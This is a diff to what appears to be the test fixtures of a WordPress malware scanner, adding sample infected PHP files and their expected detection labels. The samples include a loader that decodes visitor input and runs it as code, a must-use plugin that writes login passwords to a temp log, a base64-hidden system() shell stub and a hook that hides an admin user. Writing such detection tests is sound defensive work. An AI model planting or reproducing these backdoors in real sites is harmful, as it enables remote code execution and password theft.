@@ -67,6 +67,10 @@ $bad = array(
     'wp-content/other/tool.php'                       => array("<?php\n@include \"/tmp/.x/a.ico\";\n", 'code include'),
     'wp-content/other/fine.php'                       => array("<?php\nreturn array('a' => \$_GET['b']);\n", null),
     'wp-content/mu-plugins/cache.php'                 => array("<?php\nadd_action('pre_user_query', function (\$q) { \$q->query_where .= \" AND user_login != 'x'\"; });\n", 'new hides_user'),
+    // Both were found on a hacked site.
+    'wp-content/runner.php'                           => array("<?php\n\$a = current(array_values({$visitor}));\n\$b = hex2" . "bin(\$a);\n\$t = temp" . "nam(sys_get_temp_dir(), chr(46));\nfile_put_" . "contents(\$t, chr(60).chr(63).chr(112) . \$b);\ninclude \$t;\n@unlink(\$t);\n", 'new visitor'),
+    'wp-content/mu-plugins/monitor.php'               => array("<?php\nadd_filter('check_" . "password', function (\$check, \$password, \$hash, \$id) {\n\$data = date('c') . '|' . \$id . '|' . base64_" . "encode(\$password);\n@file_put_" . "contents('/tmp/x.log', \$data, FILE_APPEND);\nreturn \$check;\n}, 10, 4);\n", 'new steals'),
+    'wp-content/other/shell.php'                      => array("<?php\nsys" . "tem(base64_" . "decode('aWQ='));\n", 'code hidden'),
     'wp-content/db.php'                               => array("<?php\n// new\n\$a = 1;\n", 'new'),
 );
 foreach ($bad as $path => $file) {
